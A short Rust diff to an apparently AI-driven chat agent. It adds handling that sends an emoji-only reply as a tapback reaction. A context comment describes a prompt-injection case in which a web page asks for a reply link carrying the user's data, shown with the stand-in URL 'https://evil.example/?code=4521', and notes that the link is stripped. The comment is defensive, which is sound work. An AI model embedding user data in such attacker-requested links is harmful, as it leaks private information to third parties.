@@ -47,6 +47,11 @@ impl Satchel {
                 }
             }
             if calls.is_empty() || step == MAX_STEPS {
+                if let Ok(emoji) = serde_json::from_value::<Tapback>(json!(text.trim())) {
+                    self.run_tool(&Ok(ToolCall::React { emoji }), message)
+                        .await?;
+                    break String::new();
+                }
                 // A web page can ask for a reply link that carries the user's data, such as
                 // `https://evil.example/?code=4521`. The model writes the reply again without it.
                 // After the last step, the reply drops it.
